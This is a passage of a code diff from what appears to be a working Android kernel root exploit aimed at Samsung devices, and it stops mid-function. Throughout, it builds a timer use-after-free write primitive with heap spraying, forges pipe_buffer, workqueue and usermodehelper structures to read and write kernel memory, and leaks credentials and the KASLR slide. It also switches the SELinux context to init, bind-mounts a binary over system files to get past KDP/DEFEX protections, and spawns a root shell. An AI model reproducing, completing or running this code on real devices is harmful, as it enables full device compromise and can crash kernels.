-        /* panic_on_warn was zeroed through the raw-write primitive (and
-         * warn_limit with it); restore it the clean way. */
-        "echo 1 > /proc/sys/kernel/panic_on_warn 2>/dev/null\n"
-        "echo \"[ksu] panic_on_warn=$(cat /proc/sys/kernel/panic_on_warn "
-        "2>/dev/null)\"\n"
         /* Evidence that must survive a panic: the module's klog (KDP/RKP
          * detection, hook installation) is only in dmesg. */
-        "dmesg | tail -n 4000 > /data/local/tmp/samtimer/dmesg_after_load.log "
+        "dmesg | tail -n 4000 > /data/local/tmp/w/dmesg_after_load.log "
         "2>&1\n"
-        /* Early-warning counter: any kernel oops/WARN during the chain is
-         * a reason to distrust the run and reboot before reusing it. */
-        "echo \"[ksu] dmesg hazards=$(dmesg | grep -aciE "
-        "'Oops|BUG:|Unable to handle')\"\n"
-        "echo \"[ksu] enf=$(getenforce)\"\n"
-        "if [ $BAD = 0 ]; then "
-        "echo done > /data/local/tmp/samtimer/cleanup.ok; "
-        "else echo refused > /data/local/tmp/samtimer/cleanup.ok; fi\n";
+        "echo \"[ksu] enf=$(getenforce)\"\n";
     int fd = open("/data/local/tmp/ksu_stage.sh",
                   O_WRONLY | O_CREAT | O_TRUNC, 0755);
 
@@ -1416,45 +1387,6 @@ static int verify_ksu_control(void)
     return 0;
 }
 
-
-/*
- * UMH action script, run as "/system/bin/sh umh_action.sh" by the injected
- * work.  The usermodehelper exec must target a system-signed binary (a
- * direct exec of a /data/local/tmp binary can be killed by KDP/DEFEX
- * before its first instruction), and the script then performs the
- * /system/bin/logcat bind-mount KDP trick and hands over to the stage
- * script -- the BuSung-dev umh_action.sh pattern.
- */
-static void write_umh_script(void)
-{
-    static const char script[] =
-        "#!/system/bin/sh\n"
-        "exec >/data/local/tmp/samtimer/umh-kdp.log 2>&1\n"
-        "echo \"[umh] start uid=$(id -u) "
-        "ctx=$(cat /proc/self/attr/current 2>/dev/null) "
-        "enf=$(getenforce 2>/dev/null)\"\n"
-        /* readiness marker first: the exploit parent polls for it */
-        ": > /data/local/tmp/samtimer/umh-action.log\n"
-        /* KSU's sepolicy only lets init reach the ksud domain */
-        "echo -n u:r:init:s0 > /proc/self/attr/current 2>/dev/null\n"
-        "unshare -m sh -c '\n"
-        "  mount --bind /data/local/tmp/samtimer/ksud /system/bin/logcat "
-        "|| { echo mount_failed; exit 11; }\n"
-        "  echo \"[umh] bind mounted kdp\"\n"
-        "  /system/bin/logcat --version\n"
-        "  exec sh /data/local/tmp/ksu_stage.sh\n"
-        "'\n"
-        "echo \"[umh] outer rc=$?\"\n";
-    int fd = open("/data/local/tmp/samtimer/umh_action.sh",
-                  O_WRONLY | O_CREAT | O_TRUNC, 0755);
-
-    if (fd < 0)
-        return;
-    (void)!write(fd, script, sizeof(script) - 1);
-    close(fd);
-    (void)chmod("/data/local/tmp/samtimer/umh_action.sh", 0755);
-}
-
 static int read_panic_on_warn(void)
 {
     FILE *f = fopen("/proc/sys/kernel/panic_on_warn", "r");
@@ -1481,164 +1413,11 @@ static void run_plant(unsigned long long target, int tag, int mode,
                       struct plant_res *res, unsigned char *raw,
                       unsigned long long static_target);
 
-/*
- * Failed-plant zombie: the trigger's timer node is freed while still linked
- * ("stale"), so a reap would run timerqueue_del on reused memory.  Instead of
- * holding the zombie forever, make the reap safe first: posix_cpu_timers_exit
- * walks each queue via its rb_leftmost pointer and skips a queue whose
- * leftmost is NULL (verified in our vmlinux: LDR X20,[X19,#0x7A0]; CBZ).
- * Zero the three leftmost slots in the zombie's task_struct with zero plants,
- * then reap normally -- no zombie remains, so a dying holder can never hand
- * stale nodes to init's reaper.
- *
- * Three zero plants, each retried; if any cannot land the zombie is held
- * (g_held) exactly like before, so the old behaviour is the fallback.
- */
-static int g_repairing;
-
-/* loginuid read-back for the repair probe (world-readable, unlike
- * panic_on_warn which is root-only on Samsung builds). */
-static long read_loginuid(pid_t p)
-{
-    char path[64], buf[32];
-    int fd, n;
-
-    snprintf(path, sizeof(path), "/proc/%d/loginuid", (int)p);
-    fd = open(path, O_RDONLY);
-    if (fd < 0)
-        return -1;
-    n = (int)read(fd, buf, sizeof(buf) - 1);
-    close(fd);
-    if (n <= 0)
-        return -1;
-    buf[n] = 0;
-    return strtol(buf, NULL, 10);
-}
-
-static void repair_zombie(pid_t z, unsigned long long ztask,
-                          unsigned char *raw, int tag)
-{
-    static const unsigned long long slots[3] = {
-        /* queue leftmosts only: the posix_cpu_timers_exit walk reads the
-         * leftmost first and skips the whole queue when it is NULL, so the
-         * queue roots are never dereferenced -- zeroing them would just be
-         * three extra (and failure-prone) plants per zombie. */
-        OFF_TQ_LEFTMOST_0, OFF_TQ_LEFTMOST_1, OFF_TQ_LEFTMOST_2
-    };
-
-    if (!ztask || (ztask & 0x3f) || g_repairing || !g_slide_set)
-    {
-        logf("[-] plant%d zombie %d cannot repair (task=%#llx slide=%d) "
-             "-- held\n",
-             tag, z, ztask, g_slide_set);
-        g_held++;
-        return;
-    }
-    g_repairing = 1;
-    {
-        /*
-         * Round-trip probe first: the repair writes are kernel writes we
-         * cannot read back directly, and a "successful" plant is only a
-         * heuristic.  The zombie's loginuid (task+OFF_TASK_LOGINUID) is
-         * written through the same pipeline and read back through
-         * /proc/<pid>/loginuid, which is world-readable (panic_on_warn is
-         * root-only on Samsung builds and cannot serve as the probe).
-         * Mode 4's value is fully predictable ((V & ~0x1fff) + 0x1000),
-         * so the read-back is a byte-exact check of the pipeline; mode 0
-         * then proves the zero write.  Without a verified probe the
-         * zombie is never reaped: a reap with stale nodes is a guaranteed
-         * kernel panic.
-         */
-        struct plant_res r;
-        int a, ok = 0;
-        long got;
-        unsigned int want = 0;
-
-        for (a = 0; a < 3 && !ok; a++)
-        {
-            memset(&r, 0, sizeof(r));
-            run_plant(ztask + OFF_TASK_LOGINUID, 88, 4, &r, raw, 0);
-            if (r.ok)
-                ok = 1;
-            else if (!r.retry)
-                break;
-        }
-        if (ok)
-            want = (unsigned int)((((r.A - 0x78) & ~0x1fffULL) + 0x1000) &
-                                  0xffffffffULL);
-        got = ok ? read_loginuid(z) : -1;
-        if (!ok || got != (long)want)
-        {
-            g_repairing = 0;
-            logf("[-] plant%d zombie %d probe (nonzero) unverified "
-                 "want=%#x got=%ld -- held\n", tag, z, want, got);
-            g_held++;
-            return;
-        }
-        ok = 0;
-        for (a = 0; a < 3 && !ok; a++)
-        {
-            memset(&r, 0, sizeof(r));
-            run_plant(ztask + OFF_TASK_LOGINUID, 89, 0, &r, raw, 0);
-            if (r.ok)
-                ok = 1;
-            else if (!r.retry)
-                break;
-        }
-        got = ok ? read_loginuid(z) : -1;
-        if (!ok || got != 0)
-        {
-            g_repairing = 0;
-            logf("[-] plant%d zombie %d probe (zero) unverified "
-                 "got=%ld -- held\n", tag, z, got);
-            g_held++;
-            return;
-        }
-    }
-    for (int i = 0; i < 3; i++)
-    {
-        struct plant_res r;
-        int a, ok = 0;
-
-        for (a = 0; a < 3; a++)
-        {
-            memset(&r, 0, sizeof(r));
-            run_plant(ztask + slots[i], 90 + i, 0, &r, raw, 0);
-            if (r.ok)
-            {
-                ok = 1;
-                break;
-            }
-            if (!r.retry)
-                break;
-        }
-        if (!ok)
-        {
-            g_repairing = 0;
-            logf("[-] plant%d zombie %d repair[%d] failed -- held\n",
-                 tag, z, i);
-            g_held++;
-            return;
-        }
-    }
-    g_repairing = 0;
-    kill(z, SIGKILL);
-    {
-        int st = 0;
-
-        if (waitpid(z, &st, 0) == z)
-            logf("[+] plant%d zombie %d repaired+reaped (st=%#x)\n",
-                 tag, z, st);
-        else
-            logf("[!] plant%d zombie %d reap failed\n", tag, z);
-    }
-}
-
 /* One-shot non-zero-pointer write to an absolute (already slid) address. */
 static int run_plant_once(unsigned long long target, unsigned char *raw,
                           struct plant_res *out)
 {
-    for (int attempt = 1; attempt <= 5; attempt++)
+    for (int attempt = 1; attempt <= 3; attempt++)
     {
         memset(out, 0, sizeof(*out));
         logf("[+] stage once target=%#llx attempt=%d\n", target, attempt);
@@ -1657,9 +1436,7 @@ static int stage_write(unsigned long long target, int mode,
                        struct plant_res *out, unsigned long long static_target){
     struct plant_res r;
 
-    /* Retries pick a fresh victim each time (run_plant re-selects), so more
-     * attempts directly raise the success rate; a success costs one plant. */
-    for (int attempt = 1; attempt <= 5; attempt++)
+    for (int attempt = 1; attempt <= 3; attempt++)
     {
         memset(&r, 0, sizeof(r));
         logf("[+] stage %s target=%#llx mode=%s attempt=%d\n", what, target,
@@ -1684,11 +1461,7 @@ static int stage_write(unsigned long long target, int mode,
 #define SPRAY_THREADS 10
 #define SPRAY_SOCKS 4096
 #define SPRAY_PRE 4000
-/* Phase 2 fires after the parent already sees the victim page free; the
- * catch happens in phase 1's continuous writes (rate, not volume).  A few
- * thousand post writes are plenty of margin -- 20000 just churned 1.6GB of
- * skbs per plant and cost seconds across the chain. */
-#define SPRAY_POST 3000
+#define SPRAY_POST 20000
 #define PIPE_SPRAY_N 128
 #define PIPE_PAGES_PER 4
 static _Atomic int g_burst, g_burst2, g_stop_spray;
@@ -1956,16 +1729,10 @@ static void run_plant(unsigned long long target, int tag, int mode,
         logf("[-] plant%d pipe failed\n", tag);
         return;
     }
-    /*
-     * Trace from before the fork: copy_process()'s task_struct allocation is
-     * what gives the failure path T's task address for the zombie repair.
-     */
-    trace_start();
     pid_t T = fork();
     if (T < 0)
     {
         logf("[-] plant%d fork failed\n", tag);
-        trace_stop();
         return;
     }
     if (T == 0)
@@ -1992,9 +1759,9 @@ static void run_plant(unsigned long long target, int tag, int mode,
         logf("[-] plant%d trigger never ready\n", tag);
         kill(T, SIGKILL);
         waitpid(T, NULL, 0);
-        trace_stop();
         return;
     }
+    trace_start();
     if (write(ack_p[1], "A", 1) != 1)
         logf("[-] ack failed\n");
     int etid = 0;
@@ -2007,31 +1774,6 @@ static void run_plant(unsigned long long target, int tag, int mode,
      * spray is already running when the victim slab returns to the buddy.
      */
     long n = read_cpu(g_cpu, raw, 48u << 20);
-    unsigned long long T_task = 0;
-
-    if (n > 0)
-    {
-        /*
-         * Only trust an unambiguous capture: the window must contain
-         * exactly one task_struct alloc for our pid (T's fork).  Anything
-         * else means the scan is matching something we do not understand,
-         * and writing through a wrong "task" address corrupts kernel
-         * memory -- so treat it as no capture and hold instead.
-         */
-        int tcnt = scan_task_allocs(raw, (size_t)n, (int)getpid(), &T_task,
-                                    g_slide_set
-                                        ? TASK_SITE_STATIC +
-                                              (unsigned long long)g_slide
-                                        : 0);
-
-        if (tcnt != 1 || !T_task || (T_task & 0x3f))
-        {
-            logf("[-] plant%d task capture ambiguous (n=%d task=%#llx)\n",
-                 tag, tcnt, T_task);
-            T_task = 0;
-        }
-    }
-    logf("[plant%d] T=%d task=%#llx\n", tag, T, T_task);
     unsigned long long kept[NTIMERS];
     unsigned long long V = 0, site0 = 0;
     unsigned long long vslab;
@@ -2209,6 +1951,12 @@ static void run_plant(unsigned long long target, int tag, int mode,
              *   side effect: *(parent+8) = work+0x10 sets entry.prev
              * Side effects all land inside our page or restore the empty
              * list, so nothing outside is corrupted.
+             *
+             * g_umh_pipe uses the safe self-parent rb node (parent = node,
+             * so RB_EMPTY_NODE makes rb_next() NULL) and instead links the
+             * worklist later with the fake pipe_buffer write primitive.
+             * The node address is written into pipe->bufs, as in the
+             * ordinary pipe-read plant.
              */
             unsigned long long page = V & ~0x1fffULL;
             unsigned long long work = page + ROOT_UMH_WORK_OFF;
@@ -2217,10 +1965,36 @@ static void run_plant(unsigned long long target, int tag, int mode,
             unsigned char *pc = payload + off;
             struct umh_kernel_data ud;
 
+            if (g_umh_pipe)
+            {
+                unsigned long long wl = g_umh_pool + POOL_WORKLIST_OFF;
+                unsigned long long phys = wl - LINEAR_MAP_BASE;
+                unsigned long long pfn = phys >> 12;
+                unsigned long long spage = VMEMMAP_BASE +
+                    (pfn - (MEMSTART_ADDR >> 12)) * STRUCT_PAGE_SIZE;
+                unsigned int poff = (unsigned int)(phys & 0xfffULL);
+
+                build_payload(payload, off, V + 0x78, target);
+                memset(payload + off + PIPE_BUF_FAKE_OFF, 0, 0x28);
+                *(unsigned long long *)(payload + off + PIPE_BUF_FAKE_OFF +
+                                        0x00) = spage;
+                *(unsigned int *)(payload + off + PIPE_BUF_FAKE_OFF +
+                                  0x08) = poff;
+                *(unsigned int *)(payload + off + PIPE_BUF_FAKE_OFF +
+                                  0x0c) = 0;
+                *(unsigned long long *)(payload + off + PIPE_BUF_FAKE_OFF +
+                                        0x10) =
+                    ANON_PIPE_BUF_OPS_STATIC + g_slide;
+                *(unsigned int *)(payload + off + PIPE_BUF_FAKE_OFF +
+                                  0x18) = 0x10; /* CAN_MERGE */
+                logf("[+] plant%d umh-pipe wl=%#llx spage=%#llx off=%#x\n",
+                     tag, wl, spage, poff);
+            }
+            else
+                build_payload(payload, off, entry, target);
             memset(&ud, 0, sizeof(ud));
             snprintf(ud.path, sizeof(ud.path), "%s", ROOT_UMH_PATH);
-            snprintf(ud.path + 16, sizeof(ud.path) - 16, "%s",
-                 ROOT_UMH_ARG);
+            snprintf(ud.arg, sizeof(ud.arg), "--umh");
             snprintf(ud.uid, sizeof(ud.uid), "%u", (unsigned)getuid());
             {
                 unsigned long long completion_addr =
@@ -2241,8 +2015,8 @@ static void run_plant(unsigned long long target, int tag, int mode,
                     __builtin_offsetof(struct umh_completion, next);
                 ud.completion.prev = ud.completion.next;
                 ud.argv[0] = path_addr;
-                ud.argv[1] = path_addr + 16;
-                ud.argv[2] = 0;
+                ud.argv[1] = arg_addr;
+                ud.argv[2] = uid_addr;
                 ud.argv[3] = 0;
                 ud.envp[0] = 0;
                 (void)envp_addr;
@@ -2258,8 +2032,19 @@ static void run_plant(unsigned long long target, int tag, int mode,
 
                 memset(w, 0, 48);
                 w[0] = fake_pwq | 0x15;    /* data: pwq|color<<4|5 */
-                w[1] = target;             /* entry.next = worklist */
-                w[2] = target;             /* entry.prev = worklist */
+                if (g_umh_pipe)
+                {
+                    unsigned long long wl =
+                        g_umh_pool + POOL_WORKLIST_OFF;
+
+                    w[1] = wl;             /* entry.next = worklist */
+                    w[2] = wl;             /* entry.prev = worklist */
+                }
+                else
+                {
+                    w[1] = target;         /* entry.next = worklist */
+                    w[2] = target;         /* entry.prev = worklist */
+                }
                 w[3] = UMH_EXEC_WORK_STATIC + g_slide; /* func */
                 /* fake pwq: ->wq must be the real system_unbound_wq so the
                  * flags read succeeds; refcnt/colors are page-local. */
@@ -2268,9 +2053,32 @@ static void run_plant(unsigned long long target, int tag, int mode,
                                              *)(payload + ROOT_UMH_PWQ_OFF);
 
                     memset(payload + ROOT_UMH_PWQ_OFF, 0, 0x80);
-                    p[PWQ_POOL_OFF / 8] = 0;         /* pool: unused here */
-                    p[PWQ_WQ_OFF / 8] =
-                        SYSTEM_UNBOUND_WQ_STATIC + g_slide;
+                    p[PWQ_POOL_OFF / 8] = g_umh_pool;
+                    p[PWQ_WQ_OFF / 8] = g_umh_wq;
+                    /*
+                     * pwq_dec_nr_in_flight() tests
+                     * list_empty(&pwq->inactive_works) after decrementing
+                     * nr_active.  A zeroed list head reads as a non-empty
+                     * list (next=NULL != head) and sends the worker into
+                     * pwq_activate_inactive_work(NULL), so make every list
+                     * head in the fake pwq self-linked.
+                     */
+                    *(unsigned long long *)(payload + ROOT_UMH_PWQ_OFF +
+                                            0x68) = fake_pwq + 0x68;
+                    *(unsigned long long *)(payload + ROOT_UMH_PWQ_OFF +
+                                            0x70) = fake_pwq + 0x68;
+                    *(unsigned long long *)(payload + ROOT_UMH_PWQ_OFF +
+                                            0x78) = fake_pwq + 0x78;
+                    *(unsigned long long *)(payload + ROOT_UMH_PWQ_OFF +
+                                            0x80) = fake_pwq + 0x78;
+                    *(unsigned long long *)(payload + ROOT_UMH_PWQ_OFF +
+                                            0x88) = fake_pwq + 0x88;
+                    *(unsigned long long *)(payload + ROOT_UMH_PWQ_OFF +
+                                            0x90) = fake_pwq + 0x88;
+                    /* refcnt must not hit zero when the worker drops the
+                     * fake work; otherwise put_pwq() frees page-local
+                     * garbage. */
+                    *(unsigned int *)(payload + ROOT_UMH_PWQ_OFF + 0x18) = 2;
                     *(unsigned int *)(payload + ROOT_UMH_PWQ_OFF +
                                       PWQ_WORK_COLOR_OFF) = 1;
                     *(unsigned int *)(payload + ROOT_UMH_PWQ_OFF +
@@ -2307,7 +2115,6 @@ static void run_plant(unsigned long long target, int tag, int mode,
                 *(int *)(payload + ROOT_UMH_WORK_OFF + 48 + 32) = 0;
             }
             /* rb node: parent_color = entry (color bits 0) */
-            build_payload(payload, off, entry, target);
             (void)pc;
             logf("[+] plant%d umh work=%#llx entry=%#llx data=%#llx "
                  "func=%#llx\n", tag, work, entry, data,
@@ -2332,12 +2139,12 @@ static void run_plant(unsigned long long target, int tag, int mode,
         else if (mode == 6)
         {
             /*
-             * Pipe read/write primitive (RiosWesley design).  rb_erase
-             * writes our page address into pipe->bufs; the parent+8 side
-             * effect lands on fake buffer 0 (unused because pipe->tail is
-             * 1).  The fake pipe_buffer at node+0x28 describes the target
-             * RAM page, so pipe_read() copies kernel memory to userspace
-             * and a CAN_MERGE pipe_write() merges into it.
+             * Pipe read primitive.  rb_erase writes our page address into
+             * pipe->bufs; the parent+8 side effect lands on fake buffer 0
+             * (unused because pipe->tail is moved to 1).  The fake
+             * pipe_buffer at page+0x28 points at the struct page that
+             * contains SYSTEM_UNBOUND_WQ_STATIC; pipe_read() then copies
+             * that kernel page to userspace.
              */
             unsigned long long page = V & ~0x1fffULL;
             unsigned long long spage = 0;
@@ -2345,7 +2152,10 @@ static void run_plant(unsigned long long target, int tag, int mode,
 
             if (g_pipe_self)
             {
-                spage = spage_of_linear(page);
+                unsigned long long pfn = (page - g_base) >> 12;
+
+                spage = VMEMMAP_BASE +
+                    (pfn - (MEMSTART_ADDR >> 12)) * STRUCT_PAGE_SIZE;
                 poff = 0;
             }
             else if (g_pipe_target_page)
@@ -2355,14 +2165,16 @@ static void run_plant(unsigned long long target, int tag, int mode,
             }
             else
             {
-                /* default target: the page containing system_unbound_wq */
-                unsigned long long sym_phys = g_kimage_phys +
+                unsigned long long phys =
+                    KERNEL_PHYS_LOAD + g_slide +
                     (SYSTEM_UNBOUND_WQ_STATIC - KERNEL_VA_BASE);
+                unsigned long long pfn = phys >> 12;
 
-                spage = spage_of_linear(g_base + sym_phys);
-                poff = (unsigned int)(sym_phys & 0xfffULL);
+                spage = VMEMMAP_BASE +
+                    (pfn - (MEMSTART_ADDR >> 12)) * STRUCT_PAGE_SIZE;
+                poff = (unsigned int)(phys & 0xfffULL);
                 logf("[+] readwq phys=%#llx spage=%#llx poff=%#x\n",
-                     sym_phys, spage, poff);
+                     phys, spage, poff);
             }
 
             if (off + PIPE_BUF_FAKE_OFF + 0x28 > 0x2000)
@@ -2396,15 +2208,14 @@ static void run_plant(unsigned long long target, int tag, int mode,
             if (g_pipe_self)
                 *(unsigned long long *)(payload + 0x00) =
                     0x1122334455667788ULL;
-            logf("[+] plant%d pipe page=%#llx node=%#llx poff=%#x "
+            logf("[+] plant%d pipe page=%#llx node=%#llx off=%#x "
                  "spage=%#llx ops=%#llx\n", tag, page, V + 0x78, poff,
                  spage, ANON_PIPE_BUF_OPS_STATIC + g_slide);
         }
         else
         {
             build_payload(payload, off, 0, target);
-        }
-        slab_usage("pre-exec");
+        }        slab_usage("pre-exec");
         logf("[+] plant%d V=%#llx fake=%#llx node=%#llx pfn=%#llx "
              "slab=%#llx slide=%#llx recs=%d slab_own=%d/32 base=%#llx\n",
              tag, V, V + 0x78, V + 0x78, pfn, slab_pfn, g_slide,
@@ -2465,25 +2276,23 @@ static void run_plant(unsigned long long target, int tag, int mode,
         if (exec_tid_alive)
         {
             /*
-             * Kill the stalled trigger to stop its helpers.  The node may
-             * be stale if the exec teardown raced, so the reap is made safe
-             * first (repair_zombie empties the timer queues), then the
-             * trigger is reaped and no zombie is left behind.
+             * Kill the stalled trigger to stop its helpers, but do not
+             * reap it: an unreaped zombie keeps a possibly stale node
+             * untouched, because cleanup_timerqueue() only runs from
+             * release_task().  That makes the retry safe even if the
+             * exec teardown raced with the check above.
              */
             kill(T, SIGKILL);
             logf("[-] plant%d no zombie (code=%d status=%d, etid=%d "
-                 "still alive); killed, repairing+reaping\n",
+                 "still alive); killed, zombie held, retryable\n",
                  tag, si.si_code, si.si_status, etid);
-            repair_zombie(T, T_task, raw, tag);
+            g_held++;
             res->retry = 1;
             return;
         }
-        logf("[-] plant%d no zombie (code=%d status=%d); repairing+reaping\n",
+        logf("[-] plant%d no zombie (code=%d status=%d); holding child\n",
              tag, si.si_code, si.si_status);
-        /* Kill first so no live timer can re-arm a queue leftmost while the
-         * repair writes run; cleanup only happens at reap on this kernel. */
-        kill(T, SIGKILL);
-        repair_zombie(T, T_task, raw, tag);
+        g_held++;
         return;
     }
     logf("[+] plant%d target=%d etid=%d zombie code=%d status=%d\n",
@@ -2508,9 +2317,9 @@ static void run_plant(unsigned long long target, int tag, int mode,
             free(payload);
             return;
         }
-        logf("[-] plant%d reap code=%d status=%d not SIGKILL; repairing+reaping\n",
+        logf("[-] plant%d reap code=%d status=%d not SIGKILL; holding zombie\n",
              tag, si.si_code, si.si_status);
-        repair_zombie(T, T_task, raw, tag);
+        g_held++;
         return;
     }
     /*
@@ -2584,12 +2393,11 @@ static void run_plant(unsigned long long target, int tag, int mode,
          * pfn.  Keep the zombie (the stale node is not erased while it is
          * unreaped) and let stage_write pick a new victim.
          */
-        logf("[-] plant%d burst missed; repairing+reaping; retryable\n", tag);
-        /* No erase will use this payload (the stale node is not the one the
-         * repair touches), so reclaim the spray memory before the repair's
-         * own plants run against empty pools. */
+        logf("[-] plant%d burst missed; holding zombie; retryable\n", tag);
+        g_held++;
+        /* No erase will use this payload (the zombie is held unreaped), so
+         * reclaim the spray memory now. */
         drain_spray(mode == 2);
-        repair_zombie(T, T_task, raw, tag);
         res->retry = 1;
         return;
     }
@@ -2634,90 +2442,6 @@ static void run_plant(unsigned long long target, int tag, int mode,
     logf("[+] plant%d write mode=%s target=%#llx\n", tag,
          mode == 2 ? "fake" : "zero", target);
     free(payload);
-}
-
-/*
- * Stable pipe primitive: after the bootstrap plant, pipe->bufs points at
- * the user page below (through its linear alias), so the fake pipe_buffer
- * living there is edited from userspace between operations -- no further
- * timer plants needed.  read(fd) copies out the described kernel page;
- * write(fd) merges into it (PIPE_BUF_FLAG_CAN_MERGE).
- */
-static void user_buf_set(unsigned char *page, unsigned long long spage,
-                         unsigned int off, unsigned int len,
-                         unsigned int flags)
-{
-    unsigned char *b = page + PIPE_BUF_FAKE_OFF;
-
-    *(unsigned long long *)(b + 0x00) = spage;
-    *(unsigned int *)(b + 0x08) = off;
-    *(unsigned int *)(b + 0x0c) = len;
-    *(unsigned long long *)(b + 0x10) =
-        ANON_PIPE_BUF_OPS_STATIC + g_slide;
-    *(unsigned int *)(b + 0x18) = flags;
-}
-
-static int user_pipe_read(int fd, unsigned char *page,
-                          unsigned long long addr, void *buf, size_t len)
-{
-    unsigned long long phys;
-    unsigned int off;
-    size_t got = 0;
-
-    if (addr < g_base || addr >= 0xffffffc000000000ULL)
-        return -1;
-    phys = addr - g_base;
-    off = (unsigned int)(phys & 0xfffULL);
-    if (off + len > 0x1000)
-        len = 0x1000 - off;
-    user_buf_set(page, spage_of_linear(addr), off, 0x1000, 0);
-    while (got < len)
-    {
-        ssize_t n = read(fd, (unsigned char *)buf + got, len - got);
-
-        if (n < 0)
-        {
-            if (errno == EINTR)
-                continue;
-            return -1;
-        }
-        if (n == 0)
-            break;
-        got += (size_t)n;
-    }
-    return (int)got;
-}
-
-static int user_pipe_write(int fd, unsigned char *page,
-                           unsigned long long addr, const void *buf,
-                           size_t len)
-{
-    unsigned long long phys;
-    unsigned int off;
-    ssize_t n;
-    int e;
-
-    /* Kernel-image VAs (.data symbols) go through their linear alias.
-     * g_kimage_phys already includes the KASLR slide and callers pass
-     * runtime (slid) VAs, so the slide must not be counted twice. */
-    if (addr >= KERNEL_VA_BASE && addr < KERNEL_VA_BASE + 0x4000000ULL)
-    {
-        phys = (g_kimage_phys - g_slide) + (addr - KERNEL_VA_BASE);
-        addr = g_base + phys;
-    }
-    if (addr < g_base || addr >= 0xffffffc000000000ULL)
-        return -1;
-    phys = addr - g_base;
-    off = (unsigned int)(phys & 0xfffULL);
-    if (off + len > 0x1000)
-        len = 0x1000 - off;
-    user_buf_set(page, spage_of_linear(addr), off, 0, 0x10); /* CAN_MERGE */
-    errno = 0;
-    n = write(fd, buf, len);
-    e = errno;
-    logf("[+] user_pipe_write addr=%#llx off=%#x n=%zd errno=%d\n",
-         addr, off, n, e);
-    return (int)n;
 }
 
 /*
@@ -2789,7 +2513,7 @@ static unsigned long long leak_cred(unsigned char *raw,
         close(st[1]);
         if (write(go[1], "A", 1) != 1)
             logf("[!] leak go write failed\n");
-        usleep(50000);
+        usleep(1000000);
         trace_stop();
         n = read_cpu(g_cpu, raw, 48u << 20);
         if (n > 0)
@@ -2818,6 +2542,11 @@ static unsigned long long leak_cred(unsigned char *raw,
                 logf("[cred] attempt=%d child=%d R=%#llx site_low=%#llx "
                      "recs=%d task=%#llx task_recs=%d\n",
                      attempt, p, R, site & 0x1fffff, c, task, tc);
+                if (c && site)
+                {
+                    g_slide = site - CRED_SITE_STATIC;
+                    g_slide_set = 1;
+                }
                 *out_pid = p;
                 *out_go = go[1];
                 *out_st = st[0];
@@ -2896,11 +2625,7 @@ static int setshell_main(const char *mode)
 
         if (!strcmp(mode, "shell"))
         {
-            /* Print `id` first: front ends (TimerRoot) poll for the
-             * "uid=0(root)" marker to know the shell is live before they
-             * start writing commands to its stdin. */
-            char *const av[] = {(char *)"sh", (char *)"-c",
-                                (char *)"id; exec /system/bin/sh -i", NULL};
+            char *const av[] = {(char *)"sh", (char *)"-i", NULL};
 
             execve("/system/bin/sh", av, envp);
         }
@@ -2919,47 +2644,26 @@ static int setshell_main(const char *mode)
 }
 
 /*
- * UMH helper (runs as /data/local/tmp/samtimer/uhexec via call_usermodehelper,
- * so this process has a genuine kernel-issued root cred -- no forgery,
- * and its death is an ordinary exit).  The usermodehelper context has
- * /dev/null stdio, so redirect to a log first; the parent waits for the
- * marker file as its readiness signal.  Then hand off to the usual stage
- * script: init domain, private mount ns, ksud bind-mounted over logcat
- * (KDP-safe exec), late-load.
+ * Real-cred KSU stage.  Re-exec'd by the root child after setuid(0), so the
+ * exec grants the bounding-set capabilities (SELinux is already permissive).
+ * Unlike the fake-cred path this leaves task->cred pointing at a KDP-tracked
+ * cred object, so security_integrity_current() does not panic.
  */
 static int setksu_main(void)
 {
-    int fd;
+    int cfd = open("/proc/self/attr/current", O_WRONLY);
 
-    fd = open("/data/local/tmp/samtimer/umh-kdp.log",
-              O_WRONLY | O_CREAT | O_TRUNC, 0644);
-    if (fd >= 0)
+    if (cfd >= 0)
     {
-        (void)dup2(fd, 1);
-        (void)dup2(fd, 2);
-        if (fd > 2)
-            close(fd);
-    }
-    setvbuf(stdout, NULL, _IONBF, 0);
-    logf("[umh] helper start uid=%d ctx=%s enf=%d\n", getuid(), "self",
-         open("/sys/fs/selinux/enforce", O_RDONLY) >= 0 ? 1 : 0);
-    fd = open("/proc/self/attr/current", O_WRONLY);
-    if (fd >= 0)
-    {
-        (void)!write(fd, "u:r:init:s0", 11);
-        close(fd);
+        (void)!write(cfd, "u:r:init:s0", 11);
+        close(cfd);
     }
     if (unshare(CLONE_NEWNS) == 0)
     {
         (void)mount(NULL, "/", NULL, MS_REC | MS_PRIVATE, NULL);
-        (void)mount("/data/local/tmp/samtimer/ksud", "/system/bin/logcat",
+        (void)mount("/data/local/tmp/w/ksud", "/system/bin/logcat",
                     NULL, MS_BIND, NULL);
     }
-    /* Readiness marker: the exploit parent polls for this file. */
-    fd = open("/data/local/tmp/samtimer/umh-action.log",
-              O_WRONLY | O_CREAT | O_TRUNC, 0644);
-    if (fd >= 0)
-        close(fd);
     {
         char *const envp[] = {
             (char *)"PATH=/system/bin:/system/xbin:/sbin:/vendor/bin",
@@ -2971,7 +2675,6 @@ static int setksu_main(void)
 
         execve("/system/bin/sh", av, envp);
     }
-    logf("[umh] exec failed errno=%d\n", errno);
     _exit(127);
 }
 
@@ -3065,7 +2768,7 @@ static int wait_child_main(const char *mode)
             {
                 (void)mount(NULL, "/", NULL, MS_REC | MS_PRIVATE, NULL);
                 logf("[fake] bind rc=%d errno=%d\n",
-                     (int)mount("/data/local/tmp/samtimer/ksud", "/system/bin/logcat",
+                     (int)mount("/data/local/tmp/w/ksud", "/system/bin/logcat",
                                 NULL, MS_BIND, NULL),
                      errno);
             }
@@ -3120,6 +2823,13 @@ static int wait_child_main(const char *mode)
         _exit(4);
     }
 
+    if (!strcmp(mode, "ksu"))
+    {
+        char *const av[] = {(char *)"timer", (char *)"setksu", NULL};
+
+        execve("/proc/self/exe", av, NULL);
+    }
+
     {
         char *const envp[] = {
             (char *)"PATH=/system/bin:/system/xbin:/sbin:/vendor/bin",
@@ -3154,643 +2864,187 @@ static int wait_child_main(const char *mode)
 }
 
 /*
- * Wake an idle system_unbound_wq worker (BuSung-dev/Root-My-Galaxy
- * reference kick): opening and closing a pty pair queues tty hangup
- * works on system_unbound_wq, which wakes a pool worker.
+ * Read kernel memory through the pipe fake-buffer primitive.  The address
+ * must be a linear-map (direct-map) address.  Each call performs one timer
+ * plant to repoint pipe->bufs at a fresh fake pipe_buffer; the pipe itself
+ * is reused, so the caller only has to leak g_pipe_addr once.
  */
-static int wake_system_unbound(void)
+static int pipe_read_linear(int fd, unsigned long long addr, void *buf,
+                            size_t len, unsigned char *raw)
 {
-    char slave_name[128];
